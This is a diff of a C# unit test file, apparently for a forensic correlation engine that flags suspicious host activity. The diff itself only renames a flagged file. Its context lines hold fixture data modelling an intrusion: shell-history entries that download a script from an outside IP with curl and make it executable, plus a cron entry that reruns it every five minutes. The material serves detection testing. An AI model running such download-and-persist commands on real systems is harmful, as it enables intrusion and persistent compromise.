@@ -123,11 +123,11 @@ public sealed class CorrelationP5W2ExtraTests
     [Fact]
     public void P2pshare_any_positive_upload_count_arms_it_and_zero_or_junk_does_not()
     {
-        One(new[] { Torrent("/home/raj/t", up: "1"), Flag("/home/raj/t/a.rar") }, "COR-P2PSHARE-01");
-        None(new[] { Torrent("/home/raj/t", up: "0"), Flag("/home/raj/t/a.rar") }, "COR-P2PSHARE-01");
-        None(new[] { Torrent("/home/raj/t", up: "n/a"), Flag("/home/raj/t/a.rar") }, "COR-P2PSHARE-01");
-        None(new[] { Torrent("/home/raj/t", up: "-5"), Flag("/home/raj/t/a.rar") }, "COR-P2PSHARE-01");
-        None(new[] { Torrent("/home/raj/t", up: ""), Flag("/home/raj/t/a.rar") }, "COR-P2PSHARE-01");
+        One(new[] { Torrent("/home/raj/t", up: "1"), Flag("/home/raj/t/x.iso") }, "COR-P2PSHARE-01");
+        None(new[] { Torrent("/home/raj/t", up: "0"), Flag("/home/raj/t/x.iso") }, "COR-P2PSHARE-01");
+        None(new[] { Torrent("/home/raj/t", up: "n/a"), Flag("/home/raj/t/x.iso") }, "COR-P2PSHARE-01");
+        None(new[] { Torrent("/home/raj/t", up: "-5"), Flag("/home/raj/t/x.iso") }, "COR-P2PSHARE-01");
+        None(new[] { Torrent("/home/raj/t", up: ""), Flag("/home/raj/t/x.iso") }, "COR-P2PSHARE-01");
     }
 
     // ---- COR-SSHKEY-01 window ---------------------------------------------------------------------------------
@@ -337,7 +337,7 @@ public sealed class CorrelationP5W2ExtraTests
         List<Fact> Build() => new()
         {
             Xdg("/tmp/.h"), Sudo(5), Hist("curl -o /tmp/p.sh http://203.0.113.9/p.sh"), Hist("chmod +x /tmp/p.sh"), Lx("Persistence (cron)", ("source_kind", "user_crontab"), ("owner", "raj"), ("has_embedded_user_field", "False"), ("entry", "*/5 * * * * /tmp/p.sh"), ("source_file", "/var/spool/cron/crontabs/raj")),
-            AuthKey(FpA, L(-5)), SshIn(10, FpA), Torrent("/home/raj/t"), Flag("/home/raj/t/a.rar"), Enabled(0), SignIn(30), Hist("\0\u0001 ../..//"), Xdg(new string('x', 5000)),
+            AuthKey(FpA, L(-5)), SshIn(10, FpA), Torrent("/home/raj/t"), Flag("/home/raj/t/x.iso"), Enabled(0), SignIn(30), Hist("\0\u0001 ../..//"), Xdg(new string('x', 5000)),
         };
         var baseline = Dump(Run(Build())); var refs = RefsDump(Run(Build()));
         for (var seed = 1; seed <= 4; seed++) { Assert.Equal(baseline, Dump(Run(Shuffled(Build(), seed)))); Assert.Equal(refs, RefsDump(Run(Shuffled(Build(), seed)))); }
@@ -346,7 +346,7 @@ public sealed class CorrelationP5W2ExtraTests
     [Fact]
     public void Playbooks_off_still_surfaces_each_w2_chain_member()
     {
-        var facts = new List<Fact> { Xdg("/tmp/.h"), Sudo(5), Hist("curl -o /tmp/p.sh http://203.0.113.9/p.sh"), Hist("chmod +x /tmp/p.sh"), Torrent("/home/raj/t"), Flag("/home/raj/t/a.rar"), CloudRoot("/home/raj/Dropbox"), Flag("/home/raj/Dropbox/a.txt") };
+        var facts = new List<Fact> { Xdg("/tmp/.h"), Sudo(5), Hist("curl -o /tmp/p.sh http://203.0.113.9/p.sh"), Hist("chmod +x /tmp/p.sh"), Torrent("/home/raj/t"), Flag("/home/raj/t/x.iso"), CloudRoot("/home/raj/Dropbox"), Flag("/home/raj/Dropbox/a.txt") };
         var off = Run(facts, new FootprintLog(), "/nonexistent-sidecar", playbooksOff: true);
         Assert.DoesNotContain(Findings(off), f => W2Rules.Contains(f.Fields["rule_id"]));
         Assert.NotEmpty(Findings(off));
